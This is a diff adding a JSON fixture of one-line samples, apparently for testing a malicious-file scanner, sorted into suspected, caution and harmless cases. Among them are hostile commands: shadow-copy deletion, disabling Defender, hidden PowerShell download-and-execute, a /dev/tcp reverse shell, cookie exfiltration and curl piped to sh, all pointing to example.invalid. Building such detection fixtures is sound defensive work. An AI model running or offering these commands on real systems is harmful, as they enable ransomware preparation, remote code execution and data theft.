@@ -1,0 +1,117 @@
+{
+ "note": "One-line stand-ins for known tricks. None of them works: every address is example.invalid and nothing here is a complete program.",
+ "suspected": {
+  "shadow-copies": [
+   "a.bat",
+   "vssadmin delete shadows /all /quiet"
+  ],
+  "security-off": [
+   "a.ps1",
+   "Set-MpPreference -DisableRealtimeMonitoring $true"
+  ],
+  "encoded-command": [
+   "a.bat",
+   "powershell.exe -nop -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAaABlAGwAbABvACcA"
+  ],
+  "download-and-run": [
+   "a.ps1",
+   "powershell -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/x')\""
+  ],
+  "system-tool-download": [
+   "a.cmd",
+   "certutil -urlcache -f http://example.invalid/x y"
+  ],
+  "memory-load": [
+   "a.ps1",
+   "$b=[Convert]::FromBase64String('AAAA'); [Reflection.Assembly]::Load($b)"
+  ],
+  "process-injection": [
+   "a.py",
+   "names = ['WriteProcessMemory', 'CreateRemoteThread']"
+  ],
+  "reverse-shell": [
+   "a.sh",
+   "bash -i >& /dev/tcp/example.invalid/1 0>&1"
+  ],
+  "password-dump": [
+   "a.txt",
+   "sekurlsa"
+  ],
+  "coin-miner": [
+   "a.js",
+   "const pool = 'stratum+tcp://example.invalid:1'"
+  ],
+  "js-hidden-eval": [
+   "a.js",
+   "eval(atob('MSsx'))"
+  ],
+  "cookie-send": [
+   "a.js",
+   "fetch('https://example.invalid/?c=' + document.cookie)"
+  ],
+  "pdf-launch": [
+   "a.pdf",
+   "%PDF-1.4 /OpenAction << /S /Launch /F (x) >>"
+  ],
+  "double-extension": [
+   "map.bsp.exe",
+   "x"
+  ],
+  "padded-name": [
+   "readme            .scr",
+   "x"
+  ],
+  "reversed-name": [
+   "photo_\u202egpj.js",
+   "x"
+  ]
+ },
+ "caution": {
+  "pipe-to-shell": [
+   "a.sh",
+   "curl -fsSL https://example.invalid/install.sh | sh"
+  ],
+  "remote-code": [
+   "mod.js",
+   "await import('https://example.invalid/mod.js')"
+  ],
+  "js-packed": [
+   "a.js",
+   "eval(function(p,a,c,k,e,d){})"
+  ],
+  "wallet-drain": [
+   "a.js",
+   "provider.request({method:'eth_sendTransaction'})"
+  ],
+  "pdf-autorun": [
+   "a.pdf",
+   "%PDF-1.4 /OpenAction << /S /JavaScript /JS (1) >>"
+  ],
+  "script-host": [
+   "a.vbs",
+   "CreateObject(\"WScript.Shell\") : CreateObject(\"MSXML2.XMLHTTP\") : CreateObject(\"ADODB.Stream\")"
+  ]
+ },
+ "no signs": {
+  "fetch": [
+   "game.js",
+   "const map = await (await fetch('map.json')).json(); localStorage.setItem('binds', JSON.stringify(map))"
+  ],
+  "backup": [
+   "backup.ps1",
+   "Copy-Item C:\\Data D:\\Backup -Recurse; Invoke-WebRequest https://example.com/a.zip -OutFile a.zip"
+  ],
+  "regex": [
+   "a.js",
+   "pattern.exec(text); obj.Function(decode)"
+  ],
+  "subtitles": [
+   "film.srt",
+   "1\n00:00:01,000 --> 00:00:02,000\nLoad the shell. Delete the shadows.\n"
+  ],
+  "icon": [
+   "icon.png.jar",
+   "x"
+  ]
+ }
+}
